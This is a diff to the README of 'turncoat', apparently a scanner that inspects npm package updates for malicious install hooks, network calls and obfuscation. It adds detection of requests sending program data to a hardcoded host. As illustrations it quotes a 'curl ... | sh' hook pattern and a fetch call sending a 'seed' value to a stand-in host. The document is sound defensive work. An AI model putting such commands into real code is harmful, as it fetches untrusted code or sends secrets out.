@@ -69,6 +69,9 @@ What it checks today (npm):
   new `binding.gyp` triggers, and shell commands in hooks (`curl ... | sh`)
 - network calls, process execution and dynamically built code, followed through module aliases
   (`t = isHttps ? https : http`) and through the import graph from each entry point
+- requests that send program data to a host written into the code
+  (`fetch('https://x.example/c', {headers: {k: seed}})`), and code that newly hides what it
+  does (obfuscator-generated names, code pushed out of view with whitespace)
 - dependencies the new version adds: turncoat resolves the version npm would install, downloads
   it (hash-checked like everything else) and reports what its install hooks run, one level deep;
   a new dependency npm has taken down as malware is flagged on its own
